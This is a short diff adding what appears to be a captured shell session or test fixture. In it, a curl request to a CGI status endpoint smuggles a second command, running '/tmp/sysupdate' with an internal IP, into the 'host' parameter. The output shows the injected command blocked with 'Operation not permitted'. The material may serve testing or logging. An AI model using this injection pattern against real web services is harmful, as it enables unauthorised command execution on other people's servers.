@@ -1,0 +1,4 @@
+$ curl 'web.shop/cgi-bin/status?host=db;/tmp/sysupdate 10.42.0.12'
+checking db
+status: eval: line 4: /tmp/sysupdate: Operation not permitted
+exit 126
